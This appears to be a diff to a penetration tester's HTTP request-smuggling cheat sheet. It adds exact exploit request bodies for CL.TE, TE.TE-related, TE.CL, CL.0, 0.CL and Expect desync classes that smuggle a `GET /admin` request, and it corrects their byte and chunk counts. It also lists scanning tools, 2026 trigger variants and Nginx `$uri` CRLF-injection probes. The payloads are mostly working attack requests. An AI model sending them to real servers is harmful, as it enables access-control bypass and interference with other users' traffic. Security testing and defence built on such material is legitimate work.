@@ -4,6 +4,13 @@ Every detection probe and exploit body, per class, with the exact bytes and the 
 
 Legend: `[CRLF]`=`\r\n`, `§`=marker you watch for in the *second* response.
 
+Byte counts: every `Content-Length` and chunk size here matches the bytes shown (CRLF = 2 bytes; a body ends at the last visible character unless a blank line is shown). Recompute after any edit:
+
+```bash
+cl(){ python3 -c 'import sys,codecs; b=codecs.escape_decode(sys.argv[1])[0]; print(len(b), format(len(b),"x"))' "$1"; }
+cl 'GET /admin HTTP/1.1\r\nFoo: bar'     # -> 29 1d   (decimal = Content-Length, hex = chunk size)
+```
+
 ---
 
 ## 0. Pre-flight — is there anything to desync?
@@ -29,11 +36,13 @@ Content-Length: 4
 A
 X
 ```
+Front-end forwards CL=4 bytes `1\r\nA`; the back-end reads chunk `A` and waits for the next chunk line.
+
 Exploit (prefix next request with `GET /admin`):
 ```http
 POST / HTTP/1.1
 Host: target.example
-Content-Length: 35
+Content-Length: 30
 Transfer-Encoding: chunked
 
 0
@@ -41,17 +50,29 @@ Transfer-Encoding: chunked
 GET /admin HTTP/1.1
 X: X
 ```
+`0\r\n\r\n` (5) + `GET /admin HTTP/1.1\r\n` (21) + `X: X` (4) = 30.
 
 ## 2. TE.CL (front-end TE, back-end CL)
 
-Prefer HTTP Request Smuggler's differential probe (manual timing can wedge the socket).
+Prefer HTTP Request Smuggler's differential probe (manual timing can wedge the socket). Timing probe if you must:
+```http
+POST / HTTP/1.1
+Host: target.example
+Transfer-Encoding: chunked
+Content-Length: 6
+
+0
+
+X
+```
+Front-end (TE) forwards only `0\r\n\r\n` (5 bytes); the back-end (CL=6) waits for the sixth byte. Exploit:
 ```http
 POST / HTTP/1.1
 Host: target.example
 Content-Length: 4
 Transfer-Encoding: chunked
 
-5c
+41
 GPOST / HTTP/1.1
 Host: target.example
 Content-Length: 15
@@ -60,7 +81,7 @@ x=1
 0
 
 ```
-> Chunk size `5c` is hex and must equal the smuggled block length. Back-end (CL=4) reads only `5c[CRLF]`, queuing `GPOST...`.
+> Chunk data `GPOST / HTTP/1.1[CRLF]Host: target.example[CRLF]Content-Length: 15[CRLF][CRLF]x=1` = 65 bytes = hex `41`, then `[CRLF]0[CRLF][CRLF]`. Back-end (CL=4) reads only `41[CRLF]`, queuing `GPOST...`. The inner CL=15 is intentionally longer than `x=1` so the next request's bytes are swallowed. (PortSwigger's lab version uses `5c` because it carries a `Content-Type` header instead of `Host`; the size always follows the bytes.)
 
 ## 3. TE.TE (both speak TE — obfuscate so one tier ignores it)
 
@@ -123,12 +144,13 @@ Target body-ignoring routes: static files, redirects, `OPTIONS`, some 404/405 ha
 ```http
 POST /static/style.css HTTP/1.1
 Host: target.example
-Content-Length: 34
+Content-Length: 29
 Connection: keep-alive
 
 GET /admin HTTP/1.1
 Foo: bar
 ```
+`GET /admin HTTP/1.1[CRLF]` (21) + `Foo: bar` (8) = 29.
 > Second request on the socket gets the smuggled `GET /admin`.
 
 ## 8. 0.CL + early-response gadget (2025 desync endgame)
@@ -149,14 +171,15 @@ Method: send the 0.CL probe against the gadget route; a premature response = soc
 ```http
 POST / HTTP/1.1
 Host: target.example
-Content-Length: 39
+Content-Length: 45
 Expect: 100-continue
 
 GET /admin HTTP/1.1
 Host: target.example
 
 ```
-Obfuscated / folded variants to try (the Akamai case hinged on a rewritten-but-unhonoured folded Expect):
+21 + `Host: target.example[CRLF]` (22) + final `[CRLF]` (2) = 45.
+Obfuscated / folded variants to try (the Akamai case: an HTTP/1.x `OPTIONS` request with `Expect: 100-continue` in obsolete line folding):
 ```text
 Expect:[tab]100-continue
 Expect: y 100-continue
@@ -198,9 +221,41 @@ HTTP Request Smuggler "confirmation" mode sends smuggle+normal on one socket and
 ## 13. Tooling
 
 ```bash
-# Burp HTTP Request Smuggler (v3): Smuggle probe -> runs CL.TE/TE.CL/H2/0.CL/CL.0/Expect permutations
-# Turbo Intruder: scripted single-connection send for custom bodies
+# Burp HTTP Request Smuggler (v3.0, 2025; 2026 BApp update adds the HTTP Terminator vectors and a
+#   request-contamination check): Smuggle probe -> CL.TE/TE.CL/H2/0.CL/CL.0/Expect permutations
+# Turbo Intruder: scripted single-connection send for custom bodies; "0cl-find-offset" script (2025);
+#   MCP interface (2026, enable in settings)
+# Param Miner: "protocol ruler" to measure front-end header rewriting (2026)
+# crlf-powered-desync-scanner (Burp extension): https://github.com/t0xodile/crlf-powered-desync-scanner
+# turtlesec-software/crlf-desyncs: nuclei templates + labs for the Nginx $uri CRLF class
 # smuggler.py: python CL/TE permutation scanner
 # h2csmuggler: HTTP/2 cleartext upgrade smuggling
-# http1mustdie.com: 2025 desync endgame scanner (0.CL/Expect/early-response)
+# http1mustdie.com: summary and FAQ for the 2025 research (not a scanner)
 ```
+
+## 14. 2026 triggers and probes
+
+Sources: Kettle, "Meet the HTTP Terminator", 2026-08-05 (https://portswigger.net/research/can-ai-do-novel-security-research); Stacey and Righi, "CRLF-powered desync attacks", 2026-08-05 (https://portswigger.net/research/crlf-powered-desync-attacks).
+
+```text
+Duplicate matching Content-Length (CL.0 on some servers):
+  POST / HTTP/1.1 | Host: target.example | Content-Length: 29 | Content-Length: 29 | [blank] | GET /admin HTTP/1.1[CRLF]Foo: bar
+  tell: one clean request -> two responses; or your own follow-up request gets the /admin response
+Request-side multipart/byteranges (CL.0 on several implementations):
+  same shape with "Content-Type: multipart/byteranges" and one Content-Length; payload directly in the body
+  (the paper found the variant with the payload after a boundary terminator worked nowhere)
+HTTP/1.0 + Transfer-Encoding (chunked or gzip) -> CL.0 on some stacks (one case: F5 BIG-IP)
+Status-line injection: malformed protocol token (paper: "COW<") echoed into the response status line
+Range lead: multi-range Range header answered 200 instead of 206 -> possible cache confusion
+Dangling-byte RQP: smuggled request one byte short -> back-end replies only when the next request lands.
+  CROSS-USER. Describe it in the report; run it only in an approved window or on a staging mirror.
+```
+
+Nginx `$uri` CRLF class (vulnerable lines: `proxy_pass http://backend$uri;`, `return 302 https://example.com$uri;`). Inject into the path; the trailing ` HTTP/1.1` of the real request line lands in a dummy header:
+```text
+GET /%20HTTP/1.1%0d%0aTransfer-Encoding:%20x%0d%0aFoo:%20bar HTTP/1.1   -> 501 Not Implemented
+GET /%20HTTP/1.1%0d%0aExpect:%20asdf%0d%0aX:%20x HTTP/1.1               -> 417 Expectation Failed (+ Connection: close)
+GET /%20HTTP/13.37%0d%0aFoo:%20bar HTTP/1.1                            -> 505 HTTP Version Not Supported
+GET /%20HTTP/1.1%0d%0aRandom_header:%20asdf%0d%0aFoo:%20bar HTTP/1.1     -> 200 (benign control: injection accepted)
+```
+A distinct 501/417/505 against a 200 baseline shows the injected line reached the upstream. Stop there for the report; the paper's CL.TE, request-splitting and RQP escalations are cross-user. The original probes wrap the span in Hackvertor `<@urlencode_all>` tags; the minimal encoding above decodes to the same bytes.
